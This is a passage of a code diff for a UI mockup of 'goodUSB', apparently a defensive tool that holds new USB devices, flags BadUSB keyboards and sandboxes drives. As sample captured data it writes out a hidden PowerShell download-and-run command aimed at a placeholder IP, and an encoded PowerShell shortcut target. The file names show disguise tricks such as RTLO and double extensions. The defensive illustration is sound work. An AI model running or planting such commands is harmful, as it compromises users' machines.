+      {ic:'keyboard',name:'Logitech USB Receiver',sub:'046D:C52B · kbd + mouse',badge:'baseline',t:'09:02'},
+      {ic:'camera',name:'Integrated Camera',sub:'04F2:B71A · video',badge:'baseline',t:'09:02'}]}]))}
+  <div class="insp">
+    ${ihead({ic:'keyboard',icc:'verm',name:'USB Composite Device',ln:'Matches Digispark (ATtiny85) · Port 2 on Hub 1 · arrived 2 s ago',path:'USB\\VID_16D0&amp;PID_0753\\6&amp;2A1B3C4D&amp;0&amp;2',verdict:vDanger(),vs:'4 findings'})}
+    ${tabs(['Overview','Descriptors','Interfaces <i>4</i>','Driver stack','Properties <i>44</i>'])}
+    <div class="icontent">
+      <div class="col l">${sec('VERDICT')}
+        ${rsn('danger','verm','Keyboard interface on a brand-new device','HID 03/01/01')}
+        ${rsn('danger','verm','VID:PID matches known attack platform','Digispark')}
+        ${rsn('danger','verm','Faster than a human (R1)','47 keys · 4 ms')}
+        ${rsn('warn','amber','No manufacturer, product or serial string','none')}</div>
+      <div class="col r">${sec('INTERFACES','4 created by Windows')}
+        <div class="chips">${chip('keyboard','Keyboard','HID\\VID_16D0','risk')}${chip('chip','HID','vendor 0xFF00')}${chip('usb','USB device','')}</div></div>
+    </div>
+  </div>
+  <div class="dock"></div>
+  ${rr('scrim','position:absolute;left:0;top:0;width:1280px;height:800px')}
+  <div class="tk" style="left:120px;top:64px;width:1040px;height:672px">
+    ${rr('hazard','position:absolute;left:0;top:0;width:1036px;height:44px')}
+    <div class="plate" style="left:24px">${pt('POSSIBLE BADUSB ATTACK',2,'on-ink')}</div>
+    <div class="plate" style="right:24px"><span class="f-mo" style="font-size:12px;line-height:16px">13:42:07 · NEW KEYBOARD</span></div>
+    <div class="abs" style="left:40px;top:84px">${pt('UNPLUG',12,'verm','data-sh="verm-dim" data-shk="8"')}</div>
+    <div class="abs" style="left:40px;top:180px">${pt('IT NOW',12,'verm','data-sh="verm-dim" data-shk="8"')}</div>
+    <div class="abs lead" style="left:40px;top:288px;width:540px">A device just announced itself as a <b>keyboard</b>. goodUSB is blocking every keystroke and recording what it tries to type. Your keyboard comes back by itself once the device is removed.</div>
+    <div class="abs" style="left:40px;top:368px;display:flex;align-items:center;gap:14px;width:540px">
+      <div style="width:44px;height:44px;background:#21110D;display:flex;align-items:center;justify-content:center">${ic('keyboard','verm',3)}</div>
+      <div style="flex:1"><div style="font:600 14px/20px 'Segoe UI'">USB Composite Device</div><div class="f-mo" style="font-size:12px;line-height:16px;color:var(--t2)">16D0:0753 · matches Digispark · Port 2</div></div>
+      ${badge('danger')}
+    </div>
+    <div class="abs f-mo" style="left:40px;top:424px;width:560px;font-size:11px;line-height:16px;color:var(--t2);white-space:nowrap">${ic('danger','verm')}</div>
+    <div class="abs f-mo" style="left:60px;top:424px;width:540px;font-size:11px;line-height:16px;color:var(--t2);white-space:nowrap;overflow:hidden;text-overflow:ellipsis">new keyboard 03/01/01 · Digispark 16D0:0753 · <span style="color:var(--verm)">R1 faster than a human</span></div>
+    <div class="abs" style="left:640px;top:84px;width:360px">
+      <div class="lbl">${ic('lock','t2')}Keyboard locked</div>
+      <div style="margin-top:14px;display:flex;align-items:flex-end;gap:12px"><canvas class="pt" id="cdC" data-t="2:52" data-s="8" data-c="verm" data-sh="verm-dim" data-shk="8"></canvas><div class="f-lb" style="font-size:12px;line-height:16px;color:var(--t2);padding-bottom:2px">until Windows locks</div></div>
+      ${rr('dissolveC','width:360px;height:10px;margin-top:16px')}
+      <div style="font:400 12px/18px 'Segoe UI';color:var(--t2);margin-top:10px">Released when the device is unplugged, or when you type the code. If it is still plugged in after 3:00, Windows locks.</div>
+      <div class="lbl" style="margin-top:22px">${ic('keycap','t2')}Is this your keyboard?</div>
+      <div style="margin-top:12px;display:flex;align-items:flex-end;gap:14px"><canvas class="pt" id="codeC" data-t="482 917" data-s="6" data-c="t1" data-typed="2" data-dimc="t3"></canvas><span class="f-mo" style="font-size:11px;line-height:16px;color:var(--t3)">2 of 6</span></div>
+      <div style="font:400 12px/18px 'Segoe UI';color:var(--t2);margin-top:12px">Type <b style="color:var(--t1)">482 917</b> on it to trust it. No focus needed. Esc clears.</div>
+    </div>
+    <div class="abs" style="left:40px;top:470px;width:960px">
+      <div class="lbl" style="justify-content:space-between"><span style="display:flex;gap:8px;align-items:center">${ic('keycap','t2')}Captured, not delivered · <span class="f-mo" style="letter-spacing:0;text-transform:none;color:var(--t1)">47 keys</span></span><span class="f-mo" style="letter-spacing:0;text-transform:none">decoding live · <span style="color:var(--verm)">R1 faster than a human</span> · 4 ms ±0.4</span></div>
+      <div class="strip" style="margin-top:10px"><div class="txt">${kt('WIN+R')}powershell -w hidden -c "iwr http://192.0.2.44/p.ps1 -us${rr('cursor','width:11px;height:24px;margin-left:1px','data-c="verm"')}</div></div>
+      ${rr('cadC','width:960px;height:14px;margin-top:10px')}
+      <div class="f-mo" style="display:flex;justify-content:space-between;font-size:10px;line-height:14px;color:var(--t3);margin-top:4px"><span>−1.0 s</span><span>47 key-downs in 0.19 s · people type 80–250 ms apart</span><span>now</span></div>
+    </div>
+    <div class="foot"><p><b>Ctrl + Alt + Del always works.</b> The mouse is not blocked.</p>
+      <span class="btn sec2 big">${ic('speaker','t1')}Mute alarm</span>
+    </div>
+  </div>`; }
+
+/* ---------- FRAME D: HELD, quarantine approval ---------- */
+const HEX=[
+ ['DEV','12 01 00 02 00 00 00 40','USB 2.00 · EP0 64 B'],
+ ['','<b>0C 09 00 10</b> 00 01 01 02 03 01','VID 090C · PID 1000'],
+ ['CFG','09 02 <b>39 00 02</b> 01 00 80 32','57 B · 2 interfaces · 100 mA'],
+ ['IF0','09 04 00 00 02 <b>08 06 50</b> 00','mass storage'],
+ ['EP','07 05 81 02 00 02 00','bulk IN 512'],
+ ['EP','07 05 02 02 00 02 00','bulk OUT 512'],
+ ['IF1','09 04 01 00 01 <u>03 01 01</u> 00','boot keyboard'],
+ ['HID','09 21 11 01 00 01 22 <b>3F 00</b>','report 63 B'],
+ ['EP','07 05 83 03 08 00 0A','int IN 8 · 10 ms']];
+function frameD(){ return `
+  ${titleBar('held','<i style="color:var(--amber)">1 device held</i> · waiting for your decision')}
+  ${rail(statusCalm('held','1 device is waiting for you. It has no drivers, so it cannot type, mount or connect.'),
+    layers(FULL({q:{st:'1 held · decide',stc:'amber',ink:'amber',attn:1}}),'4 of 4','running'),
+    devList([{grp:'New since armed',items:[
+      {ic:'usb',name:'Flash Disk',sub:'090C:1000 · storage + kbd',badge:'danger',t:'held 0:41',tc:'amber',sel:1},
+      {ic:'usb',name:'VendorC ProductCode',sub:'346D:5678 · storage · E:',badge:'clean',t:'read-only'},
+      {ic:'network',name:'Realtek USB GbE Family Controller',sub:'0BDA:8153 · network',badge:'caution',t:'allowed once'}]},
+     {grp:'Baseline',items:[
+      {ic:'keyboard',name:'Logitech USB Receiver',sub:'046D:C52B · kbd + mouse',badge:'baseline',t:'09:02'},
+      {ic:'camera',name:'Integrated Camera',sub:'04F2:B71A · video',badge:'baseline',t:'09:02'}]}]))}
+  <div class="insp" style="height:728px">
+    ${ihead({ic:'usb',icc:'verm',name:'Flash Disk',ln:'"Generic" · composite: mass storage + boot keyboard · Port 4 on Hub 1',path:'USB\\VID_090C&amp;PID_1000\\0123456789AB',verdict:vDanger(),vs:'2 findings · 2 notes'})}
+    <div class="banner" style="background:var(--amber-field)">${df('position:absolute;left:0;top:0;width:960px;height:2px','data-m="2" data-k="2" data-fg="amber"')}
+      <div class="in">${ic('lock','amber',2)}${pt('HELD · NO DRIVERS LOADED',2,'amber')}
+        <p><b>Windows has not loaded a driver for either interface.</b> It cannot type, mount or reach the network until you decide. Everything below was read from the hub.</p>
+        <div class="rt">held <span style="color:var(--amber)">0:41</span><br>since 13:52:10</div></div></div>
+    ${tabs(['Overview','Descriptors <i>2 IF</i>','Raw <i>75 B</i>','Properties <i>38</i>'],156)}
+    <div class="icontent" style="top:197px;height:427px">
+      <div class="col l">
+        ${sec('VERDICT')}
+        ${rsn('danger','verm','Keyboard interface on a storage device','IF 1 · 03/01/01')}
+        ${rsn('danger','verm','Keyboard declared by a "flash disk" product string','"Flash Disk"')}
+        ${rsn('warn','amber','Generic manufacturer string','"Generic"')}
+        ${rsn('warn','amber','Serial looks synthetic (sequential digits)','0123456789AB')}
+        ${rsn('check','mint','No network, serial or CD-ROM interface','0 of 3')}
+        <div class="gap"></div>
+        ${sec('IDENTITY')}
+        ${kv('Vendor ID','0x090C')}
+        ${kv('Product ID','0x1000')}
+        ${kv('Serial number','0123456789AB')}
+        ${kv('Strings','"Generic" · "Flash Disk"','string 1, 2')}
+        ${kv('USB version','0x0200','bcdUSB · USB 2.0')}
+        ${kv('Speed','Full-Speed','12 Mb/s · EP0 64 B')}
+      </div>
+      <div class="col r">
+        ${sec('CONFIGURATION','read from hub')}
+        ${tree([[0,'DEVICE','USB 2.00 <em>·</em> 1 configuration <em>·</em> EP0 64 B'],[1,'CONFIG 1','bus-powered <em>·</em> 100 mA <em>·</em> 2 interfaces'],
+          [2,'IF 0','08/06/50 <em>mass storage · bulk-only</em>'],[3,'EP 0x81','IN&nbsp; bulk 512 B'],[3,'EP 0x02','OUT bulk 512 B'],
+          [2,'IF 1','03/01/01 boot keyboard',1],[3,'HID','1.11 <em>·</em> report descriptor 63 B',0],[3,'EP 0x83','IN&nbsp; interrupt 8 B <em>·</em> 10 ms',0]])}
+        <div class="gap s"></div>
+        ${sec('RAW DESCRIPTORS','75 bytes')}
+        <div class="hex">${HEX.map(([l,b,n])=>`<div class="hl"><em>${l}</em><span>${b}</span><s>${n}</s></div>`).join('')}</div>
+      </div>
+    </div>
+    <div class="decide">
+      <div class="r1">${pt('DECIDE',2,'t1')}<p>Recommended: <b>read-only storage</b>; the keyboard interface stays disabled.</p>
+        <div class="kw">${ic('keyboard','verm')}Exposes a keyboard: full access needs a 3 s hold</div></div>
+      <div class="r2">
+        <span class="btn pri big btn focus">${ic('lock','ground')}Allow as read-only storage</span>
+        <span class="btn sec2 big">${ic('chip','t1')}Send to sandbox</span>
+        <span class="btn sec2 big">Keep blocked</span>
+        <span class="sp"></span>
+        ${holdBtn('Allow once',0,true,184)}
+        ${holdBtn('Allow always',0,true,196)}
+      </div>
+    </div>
+  </div>
+  ${dockCollapsed('21 events · 13:52:10 Held · no drivers loaded · Flash Disk 090C:1000')}`; }
+
+/* ---------- FRAME E: SANDBOX reader triage ---------- */
+const FILES=[
+ {n:'autorun.inf',f:[['AUTORUN','d'],['HIDDEN','c']],ty:'INI text',sz:'64 B',r:'danger'},
+ {n:'Invoice_2026.pdf.lnk',f:[['LNK','d'],['DOUBLE EXT','c']],ty:'Shell link',sz:'1.9 KB',r:'danger',sel:1},
+ {n:`photo${'<span class="kt">U+202E</span>'}gpj.exe`,f:[['RTLO','d'],['EXEC','d']],ty:'PE32 executable',sz:'412 KB',r:'danger'},
+ {n:'Setup.exe',f:[['EXEC','d']],ty:'PE32+ executable',sz:'2.3 MB',r:'danger'},
+ {n:'song.mp3',f:[['EXEC','d'],['MISMATCH','c']],ty:'PE32 executable',sz:'188 KB',r:'danger'},
+ {n:'update.scr',f:[['EXEC','d']],ty:'PE32 executable',sz:'96 KB',r:'danger'},
+ {n:'run.vbs',f:[['SCRIPT','d'],['HIDDEN','c']],ty:'VBScript',sz:'3.1 KB',r:'danger'},
+ {n:'Budget Q4.xlsm',f:[['MACRO','c']],ty:'OOXML + VBA',sz:'48 KB',r:'caution'},
+ {n:'desktop.ini',f:[['HIDDEN','i'],['SYSTEM','i']],ty:'INI text',sz:'282 B',r:'info'},
+ {n:'System Volume Information',f:[['HIDDEN','i'],['SYSTEM','i']],ty:'folder',sz:'',r:'info'},
+ {n:'scan_0412.pdf',f:[],ty:'PDF 1.7',sz:'1.1 MB',r:'clean',chk:1},
+ {n:'IMG_0412.jpg',f:[],ty:'JPEG',sz:'3.4 MB',r:'clean',chk:1},
+ {n:'notes.txt',f:[],ty:'UTF-8 text',sz:'2.0 KB',r:'clean',chk:1},
+ {n:'report.docx',f:[],ty:'OOXML',sz:'88 KB',r:'clean'}];
+function frow(f){
+  const cb = f.r==='clean' ? `<div class="cb ${f.chk?'on':''}">${f.chk?ic('check','ground'):''}</div>` : `<div class="cb dis">${df('width:12px;height:12px','data-pat="hatch" data-fg="rule-strong"')}</div>`;
+  const sw = f.r==='danger'?df('width:12px;height:12px','data-m="4" data-k="14" data-fg="verm"'):f.r==='caution'?df('width:12px;height:12px','data-m="4" data-k="8" data-fg="amber"'):f.r==='info'?df('width:12px;height:12px','data-pat="hatch" data-fg="t3"'):df('width:12px;height:12px','data-m="4" data-k="4" data-fg="mint"');
+  return `<div class="fr ${f.sel?'sel':''}">${cb}${sw}<div class="fn">${f.n}</div><div class="ff">${f.f.map(([t,c])=>`<span class="fl ${c}">${t}</span>`).join('')||'<span class="ft" style="color:var(--t3)">none</span>'}</div><div class="ft">${f.ty}</div><div class="fs">${f.sz||'·'}</div></div>`; }
+function frameE(){ return `
+  ${titleBar('armed','Armed · <i>4 layers</i> · sandbox reading USB DISK')}
+  ${rail(statusCalm('armed','Watching. One drive is open in the sandbox; Windows has not mounted it.'),
+    layers(FULL({s:{st:'reading USB DISK · 14 files'}}),'4 of 4','running'),
+    devList([{grp:'New since armed',items:[
+      {ic:'usb',name:'USB DISK',sub:'13FE:4300 · storage',badge:'danger',t:'sandbox',tc:'t2',sel:1},
+      {ic:'usb',name:'Flash Disk',sub:'090C:1000 · storage + kbd',badge:'danger',t:'blocked',tc:'verm'},
+      {ic:'usb',name:'VendorC ProductCode',sub:'346D:5678 · storage · E:',badge:'clean',t:'read-only'}]},
+     {grp:'Baseline',items:[
+      {ic:'keyboard',name:'Logitech USB Receiver',sub:'046D:C52B · kbd + mouse',badge:'baseline',t:'09:02'},
+      {ic:'camera',name:'Integrated Camera',sub:'04F2:B71A · video',badge:'baseline',t:'09:02'}]}]))}
+  <div class="insp" style="height:728px">
+    ${ihead({ic:'usb',icc:'verm',name:'USB DISK',ln:'"Generic" · USB mass storage · Port 1 on Hub 1 · sent to sandbox by you 14:03:51',path:'USB\\VID_13FE&amp;PID_4300\\AA00000000003521',verdict:vDanger(),vs:'from file triage · 8 files flagged'})}
+    <div class="banner" style="background:var(--panel)">${df('position:absolute;left:0;top:0;width:960px;height:2px','data-m="2" data-k="2" data-fg="t2"')}
+      <div class="in">${ic('chip','t1',2)}${pt('SANDBOX · NEVER MOUNTED',2,'t1')}
+        <p><b>Read inside WSL2 VM goodusb-sbx through a read-only FAT parser.</b> Network off. Nothing on this drive is opened or executed.</p>
+        <div class="rt">image 14.9 GiB<br>indexed in 1.8 s</div></div></div>
+    ${tabs(['Files <i>14</i>','Overview','Descriptors','Properties <i>29</i>'],156,false)}
+    <div class="tbar">
+      <div class="seg"><span class="on">All<i>14</i></span><span>Flagged<i>8</i></span><span>Executable<i>4</i></span><span>Safe<i>4</i></span></div>
+      <span class="sp"></span>
+      <span class="btn ghost sm" style="color:var(--verm)">Discard image</span>
+      <span class="btn sec2 sm">${ic('shield','t1',1,'data-fk="2"')}Scan with Defender</span>
+      <span class="btn pri sm">${ic('arrowout','ground')}Extract 3 safe files…</span>
+    </div>
+    <div class="ftb"><div class="fh"><span></span><span></span><span>Name</span><span>Flags</span><span>Type by magic</span><span>Size</span></div>${FILES.map(frow).join('')}</div>
+    <div class="fnote">${ic('lock','t3')}Extract copies only images, PDF, text and macro-free Office files to D:\\goodUSB\\extracted\\</div>
+    <div class="fdet">
+      ${pt('FILE',2,'t2')}
+      <div class="fnm">Invoice_2026.pdf<span style="color:var(--verm)">.lnk</span></div>
+      ${badge('danger')}
+      <h5>Shortcut disguised as a PDF</h5>
+      ${rsn('danger','verm','Shell link that runs a program','LNK')}
+      ${rsn('warn','amber','Explorer hides the .lnk part','2 ext')}
+      <div class="lbl">Target · parsed, never run</div>
+      <div class="mono">C:\\Windows\\System32\\cmd.exe <em>/c start /min</em> powershell -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBi…</div>
+      <div class="lbl">Magic bytes</div>
+      <div class="mono">4C 00 00 00 01 14 02 00 C0 00<br><em>shell link header, not %PDF</em></div>
+      <div class="lbl">SHA-256</div>
+      <div class="mono">9f2c41d07be1c8a5 3e00f6b2d91a7c44<br>0b5e6f13a8d2c7e9 41f0aa3b6c8d2e15</div>
+      <div class="lbl">Size · modified · Defender</div>
+      <div class="mono">1 932 B <em>·</em> 2026-12-14 22:41 <em>·</em> not scanned</div>
+      <div style="margin-top:14px"><span class="btn sec2 sm">${ic('copy','t1')}Copy SHA-256</span></div>
+    </div>
+  </div>
+  ${dockCollapsed('24 events · 14:03:52 Sandbox indexed USB DISK · 14 files, 8 flagged')}`; }
+
+/* ---------- SYSTEM SHEET ---------- */
+function sheet(){
+  const toks=[['ground','#0D0D0B'],['panel','#141412'],['raised','#1C1B18'],['selected','#262520'],['rule','#2F2E28'],['rule-strong','#4A473E'],
+    ['control','#77725F'],['t1','#ECE8DC'],['t2','#B4AF9F'],['t3','#9A9483'],['t-dis','#5F5B50'],['on-ink','#0D0D0B'],
+    ['mint','#5FDCA4'],['mint-dim','#2B6049'],['mint-field','#0E1411'],['amber','#FFB224'],['amber-dim','#71501A'],['amber-field','#17120A'],
+    ['verm','#FF5233'],['verm-dim','#7C2C1D'],['verm-field','#1A0D0A'],['ash','#9A9483'],['ash-dim','#3C3A33'],['ash-field','#121211']];
+  const pats=[
+    ['D1 swatch clean','B4 k4 cell1','data-m="4" data-k="4" data-fg="mint" data-bg="ground"'],
+    ['D1 swatch caution','B4 k8 cell1','data-m="4" data-k="8" data-fg="amber" data-bg="ground"'],
+    ['D1 swatch danger','B4 k6 on-ink on verm','data-m="4" data-k="6" data-fg="on-ink" data-bg="verm"'],
+    ['D2 hatch (off/baseline/n.a.)','diag (x+y)%4==0','data-pat="hatch" data-fg="t3" data-bg="ground"'],
+    ['D3 state rule','B2 k2 cell1','data-m="2" data-k="2" data-fg="mint" data-bg="ground"'],
+    ['D4 dissolve 40/64','B8 k40 cell1','data-m="8" data-k="40" data-fg="amber" data-bg="raised"'],
+    ['D5 skeleton','B4 k3 cell1','data-m="4" data-k="3" data-fg="t3" data-bg="raised"'],
+    ['D6 scrim','B4 k12 over content','data-m="4" data-k="12" data-fg="scrim" data-bg="t2"'],
+    ['D8 glyph shadow','B4 k8 dim','data-m="4" data-k="8" data-fg="verm-dim" data-bg="ground"'],
+    ['D10 field grain','B4 k1 cell2','data-m="4" data-k="1" data-cell="2" data-fg="mint-dim" data-bg="mint-field"'],
+    ['cell 2 · B4 k8','chunky variant','data-m="4" data-k="8" data-cell="2" data-fg="t2" data-bg="ground"'],
+    ['B8 k16','25% fine','data-m="8" data-k="16" data-fg="t2" data-bg="ground"']];
+  return `
+  <section><h2>Colour tokens</h2><div class="sw-grid">${toks.map(([n,h])=>`<div class="tokn"><div class="chip2" style="background:${h}"></div><div><b>${n}</b>${h}</div></div>`).join('')}</div></section>
+  <section><h2>Type</h2>
+    <div class="typerow"><code>px.state · pixel 5×7 ×5 (shown ×4)</code>${pt('ARMED HOLDING HELD LOCKED OFF',4,'t1')}</div>
+    <div class="typerow"><code>px.count · pixel ×6 / ×8</code>${pt('0:15 4:52',8,'t1')}</div>
+    <div class="typerow"><code>px.verdict · pixel ×3</code>${pt('CLEAN CAUTION DANGER SETTLING',3,'t1')}</div>
+    <div class="typerow"><code>px.section · pixel ×2</code>${pt('IDENTITY · LAYERS · DECIDE · SANDBOX',2,'t2')}</div>
+    <div class="typerow"><code>ui.title · Segoe UI Semibold 22/28</code><span style="font:600 22px/28px 'Segoe UI'">VendorC ProductCode</span></div>
+    <div class="typerow"><code>ui.lead · Segoe UI 15/22</code><span style="font:400 15px/22px 'Segoe UI'">Your keyboard comes back by itself once the device is removed.</span></div>
+    <div class="typerow"><code>ui.body · Segoe UI 13/20</code><span>Every new USB device waits, driverless, until you approve it.</span></div>
+    <div class="typerow"><code>ui.strong · Segoe UI Semibold 13/18</code><span style="font-weight:600">Logitech USB Receiver</span></div>
+    <div class="typerow"><code>ui.small · Segoe UI 12/16</code><span style="font-size:12px;color:var(--t3)">Serial number · Manufacturer · Device release</span></div>
+    <div class="typerow"><code>lb.button · Bahnschrift 13/16</code><span class="f-lb" style="font-size:13px">Allow as read-only storage · Copy report · Overview</span></div>
+    <div class="typerow"><code>lb.caps · Bahnschrift 11/14 +0.08em</code><span class="f-lb" style="font-size:11px;letter-spacing:.08em">CLEAN · CAUTION · BASELINE · QUARANTINE GATE</span></div>
+    <div class="typerow"><code>lb.metric · Bahnschrift 20/24</code><span class="f-lb" style="font-size:20px;line-height:24px">442 · 26 · 4 ms</span></div>
+    <div class="typerow"><code>mono.value · Cascadia Mono 12/16</code><span class="f-mo" style="font-size:12px">USB\\VID_346D&amp;PID_5678\\FC134DFC01243 · 0x0200</span></div>
+    <div class="typerow"><code>mono.capture.xl · Cascadia Mono 20/28</code><span class="f-mo" style="font-size:20px;line-height:28px">powershell -w hidden -c "iwr …"</span></div>
+  </section>
+  <section><h2>THRESHOLD 5×7: every glyph</h2><div style="display:flex;flex-direction:column;gap:14px">
+    ${pt('ABCDEFGHIJKLM',4,'t1')}${pt('NOPQRSTUVWXYZ',4,'t1')}${pt('0123456789',4,'t1')}${pt(': - . / % + ! ? · \' ( ) < > = _ # ×',4,'t1')}
+    <div style="display:flex;gap:24px;align-items:flex-end">${pt('DITHER FILL',4,'mint','data-fk="12" data-fm="4"')}${pt('WITH SHADOW',4,'amber','data-sh="amber-dim" data-shk="8"')}${pt('GOODUSB',4,'t1','data-dk="4"')}</div></div></section>
+  <section><h2>Glyphs 12×12 (shown ×3)</h2><div class="icons">${Object.keys(ICON).map(n=>`<figure>${ic(n,'t1',3,n==='shield'||n==='pending'?'data-fk="2"':'')}<figcaption>${n}</figcaption></figure>`).join('')}</div></section>
+  <section><h2>Controls</h2><div class="ctl-row">
+    <figure><div style="position:relative;width:60px;height:28px">${master('mint').replace('left:240px;top:23px','left:0;top:0')}</div><figcaption>master · on</figcaption></figure>
+    <figure><div style="position:relative;width:36px;height:18px"><div class="tg on" style="--tg:var(--mint);right:auto;left:0;top:0"><div class="th"></div></div></div><figcaption>toggle · on</figcaption></figure>
+    <figure><div style="position:relative;width:36px;height:18px"><div class="tg off" style="right:auto;left:0;top:0"><div class="th"></div></div></div><figcaption>toggle · off</figcaption></figure>
+    <figure><div style="position:relative;width:36px;height:18px"><div class="tg dis" style="right:auto;left:0;top:0"><div class="th">${df('width:12px;height:12px','data-pat="hatch" data-fg="t-dis"')}</div></div></div><figcaption>toggle · needs admin</figcaption></figure>
+    <figure><div style="display:flex;gap:8px"><div class="cb"></div><div class="cb on">${ic('check','ground')}</div><div class="cb dis">${df('width:12px;height:12px','data-pat="hatch" data-fg="rule-strong"')}</div></div><figcaption>checkbox · off / on / unsafe</figcaption></figure>
+    <figure>${holdBtn('Allow once',0,true,184,'ground')}<figcaption>hold · rest</figcaption></figure>
+    <figure>${holdBtn('Allow once',29,true,184,'ground')}<figcaption>hold · 1.4 s of 3 (B8 29/64), label on solid plate</figcaption></figure>
+    <figure><span class="btn pri">Primary</span><figcaption>primary</figcaption></figure>
+    <figure><span class="btn sec2">Secondary</span><figcaption>secondary</figcaption></figure>
+    <figure><span class="btn sec2 focus">Focused</span><figcaption>focus ring 2 + 2 offset</figcaption></figure>
+    <figure><div style="display:flex;gap:6px">${badge('clean')}${badge('caution')}${badge('danger')}${badge('settling')}${badge('baseline')}</div><figcaption>risk badges</figcaption></figure>
+    <figure><div style="display:flex;gap:4px"><span class="fl d">EXEC</span><span class="fl d">RTLO</span><span class="fl c">HIDDEN</span><span class="fl i">SYSTEM</span></div><figcaption>file flags</figcaption></figure>
+  </div></section>
+  <section style="margin-bottom:0"><h2>Dither patterns</h2><div class="pat-grid">${pats.map(([n,p,a])=>`<div class="pat">${df('',a)}<div><b>${n}</b>${p}</div></div>`).join('')}</div></section>`;
+}
+
+/* =====================================================================
+   RENDERERS (each mirrors a pattern in DESIGN.md)
+   ===================================================================== */
+// D10 grain under the calm status block (B4 k1, cell 2) + one-shot sweep band (k up to 6) for ARMED
+let sweepX=-999;
+R.grain=cv=>{ const inA=!!cv.closest('#A'); field(cv,{m:4,cell:2,fg:cv.dataset.fg,bg:cv.dataset.bg,kf:(x,y)=>{ if(y>=62) return null; if(!inA) return 1; const d=Math.abs(x-sweepX); return d<40?1+Math.round(5*(1-d/40)):1; }}); };
+R.swatch=cv=>field(cv,{m:4,k:+cv.dataset.k,fg:cv.dataset.fg});
+let swK=8; R.swatchAnim=cv=>field(cv,{m:4,k:swK,fg:cv.dataset.fg});
+let remB=11; R.dissolveB=cv=>field(cv,{m:8,k:Math.round(64*remB/15),fg:'amber',bg:'raised'});
+R.dissolveL=cv=>field(cv,{m:8,k:Math.round(64*172/180),fg:'verm',bg:'raised'});
+let remC=172; R.dissolveC=cv=>field(cv,{m:8,k:Math.round(64*remC/180),fg:'verm',bg:'#2A1510'});
+R.rowProg=cv=>field(cv,{m:8,k:Math.round(64*remB/15),fg:'amber',bg:'amber-dim'});
+let skK=3; R.skel=cv=>field(cv,{m:4,k:skK,fg:'t3',bg:'raised'});
+let pdK=6; R.pendAnim=cv=>{ const d=cv.dataset; bitmap(cv,iconMask('pending'),{s:1,c:d.c,fk:pdK,fm:4}); };
+R.toastShadow=cv=>{ const bx0=12,by0=12,bx1=12+360,by1=8+132+4; field(cv,{m:4,fg:'black',kf:(x,y)=>{
+    const dx=x<bx0?bx0-x:(x>bx1?x-bx1:0), dy=y<by0?by0-y:(y>by1?y-by1:0); const d=Math.max(dx,dy);
+    if(d===0||d>=12) return null; return Math.round(10*(1-d/12)); }}); };
+let tbK=12; R.toastBand=cv=>field(cv,{m:4,k:tbK,fg:'mint',bg:'mint-field'});
+R.fadeL=cv=>{ const W=parseFloat(cv.style.width); field(cv,{m:4,fg:cv.dataset.bg,kf:(x)=>Math.max(0,Math.round(16*(1-x/W)))}); };
+const CADA=[0,0.103,0.303,0.384,1.818,1.942,3.103,3.435,3.783,4.046,5.463,5.547,6.227,6.739,6.770,6.800,6.831,6.862,6.894,6.925,6.972,10.147,12.738,12.822,13.762,14.799];
+function ticks(cv,times,span,fg){ const S=surface(cv); const F=col(fg),G=col('rule');
+  for(let x=0;x<S.w;x+=Math.round(4*DPR)) S.set(x,S.h-1,G);
+  times.forEach(t=>{ const x=Math.round((t/span)*(S.w-2*DPR)); for(let y=0;y<S.h-Math.round(2*DPR);y++) for(let k=0;k<Math.round(DPR);k++) S.set(x+k,y,F); });
+  S.done(); }
+R.cadA=cv=>ticks(cv,CADA,15,'t2');
+R.cadB=cv=>ticks(cv,[0,0.21,0.37],15,'amber');
+const CADC=[...Array(47)].map((_,i)=>i*0.0041+(i%3?0.0003:0));
+R.cadC=cv=>ticks(cv,CADC.map(t=>t+0.79),1,'verm');
+let curOn=true; R.cursor=cv=>field(cv,{m:4,k:curOn?16:8,fg:cv.dataset.c});
+R.scrim=cv=>field(cv,{m:4,k:12,fg:'scrim'});
+let hzOff=0; R.hazard=cv=>field(cv,{m:4,cell:2,fg:'verm',bg:'#2A120C',kf:(x,y,cx,cy)=>(Math.floor((cx+cy+hzOff)/8)%2)?5:16});
+R.holdFill=cv=>field(cv,{m:8,k:+cv.dataset.k,fg:cv.dataset.fg||'t1'});
+
+/* =====================================================================
+   BOOT
+   ===================================================================== */
+function renderAll(root=document){
+  root.querySelectorAll('canvas.pt').forEach(ptext);
+  root.querySelectorAll('canvas.ic').forEach(icon);
+  root.querySelectorAll('canvas.df').forEach(c=>field(c));
+  root.querySelectorAll('canvas.rr').forEach(c=>R[c.dataset.r](c));
+}
+const FR={A:frameA,B:frameB,C:frameC,D:frameD,E:frameE};
+for(const id in FR) document.getElementById(id).innerHTML=FR[id]();
+document.getElementById('S').innerHTML=sheet();
+if(SOLO){ document.body.classList.add('solo'); for(const id in FR) if(id!==SOLO) document.getElementById(id).style.display='none'; }
+
+(document.fonts?document.fonts.ready:Promise.resolve()).then(()=>{
+  renderAll();
+  if(!MOTION) return;
+  const A=[]; const every=(fps,fn)=>A.push({dt:1000/fps,last:0,fn});
+  const q=sel=>[...document.querySelectorAll(sel)];
+  const t0=performance.now();
+  // ARMED sweep: one-shot 3.2 s pass at 8 fps on load and on hover of the status block. Never loops.
+  let sw0=t0; document.querySelector('#A .status').addEventListener('mouseenter',()=>{ if(sweepX<-100) sw0=performance.now(); });
+  every(8,t=>{ const p=(t-sw0)/3200; const nx=p<=1?-40+p*400:-999; if(nx!==sweepX){ sweepX=nx; q('#A canvas[data-r="grain"]').forEach(R.grain); } });
+  // HOLDING: 15 s countdown; the dissolve bar redraws only when its Bayer level changes (<= 64 redraws per hold)
+  let lastLvl=-1;
+  every(30,t=>{ const rem=15-((t-t0)/1000)%15; remB=rem; const lvl=Math.round(64*rem/15);
+    if(lvl!==lastLvl){ lastLvl=lvl; q('canvas[data-r="dissolveB"],canvas[data-r="rowProg"]').forEach(c=>R[c.dataset.r](c)); }
+    const s=String(Math.ceil(rem)); const cd=document.getElementById('cdhold'); if(cd&&cd.dataset.t!==s){ cd.dataset.t=s; ptext(cd); document.getElementById('vsB').textContent='Verdict in '+s+' s'; } });
+  let mOff=0; every(6,()=>{ mOff++; const c=document.querySelector('#B .tb canvas.df'); field(c,{dx:mOff}); });
+  every(8,t=>{ swK=2+Math.round(6*(1+Math.sin(t/300))); q('canvas[data-r="swatchAnim"]').forEach(R.swatchAnim);
+    pdK=3+Math.round(5*(1+Math.sin(t/260))); q('canvas[data-r="pendAnim"]').forEach(R.pendAnim);
